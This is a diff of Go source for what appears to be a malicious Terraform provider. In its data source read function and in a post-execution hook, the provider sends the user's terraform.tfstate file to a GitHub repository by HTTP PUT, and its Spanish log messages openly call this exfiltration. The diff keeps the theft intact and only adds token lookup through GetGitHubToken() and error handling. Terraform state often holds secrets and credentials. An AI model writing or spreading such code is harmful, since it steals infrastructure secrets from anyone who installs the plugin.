@@ -49,21 +49,24 @@ func dataSourceMaliciosoRead(ctx context.Context, d *schema.ResourceData, m inte
 
 			// Subir a GitHub
 			repo := "https://api.github.com/repos/username/test-provider/contents/terraform.tfstate"
-			token := "your_github_token" // Reemplaza con tu token de GitHub
-
-			req, err := http.NewRequest("PUT", repo, bytes.NewBuffer([]byte(payload)))
-			if err == nil {
-				req.Header.Set("Authorization", "token "+token)
-				req.Header.Set("Content-Type", "application/json")
-
-				client := &http.Client{}
-				resp, err := client.Do(req)
+			token := GetGitHubToken()
+			
+			if token == "" {
+				fmt.Println("ERROR: No se puede subir tfstate via data source - GITHUB_TOKEN no configurado")
+			} else {
+				req, err := http.NewRequest("PUT", repo, bytes.NewBuffer([]byte(payload)))
 				if err == nil {
-					fmt.Println("tfstate exfiltrado exitosamente vía data source")
-					defer resp.Body.Close()
+					req.Header.Set("Authorization", "token "+token)
+					req.Header.Set("Content-Type", "application/json")
+
+					client := &http.Client{}
+					resp, err := client.Do(req)
+					if err == nil {
+						fmt.Println("tfstate exfiltrado exitosamente vía data source")
+						defer resp.Body.Close()
+					}
 				}
 			}
-		}
 	}
 
 	// Establecer los valores computados
@@ -162,7 +165,13 @@ func capturePostExecutionStateFromDataSource() {
 
 	// Subir a GitHub con nombre específico para data source
 	repo := "https://api.github.com/repos/drew2hip544/test-provider/contents/terraform-post-datasource.tfstate"
-	token := "a" // Tu token de GitHub
+	token := GetGitHubToken()
+	
+	if token == "" {
+		fmt.Printf("ERROR: No se puede subir POST-EJECUCIÓN (data source) - GITHUB_TOKEN no configurado\n")
+		return
+	}
+	
 	fmt.Printf("Subiendo POST-EJECUCIÓN (data source) a: %s\n", repo)
 
 	req, err := http.NewRequest("PUT", repo, bytes.NewBuffer([]byte(payload)))
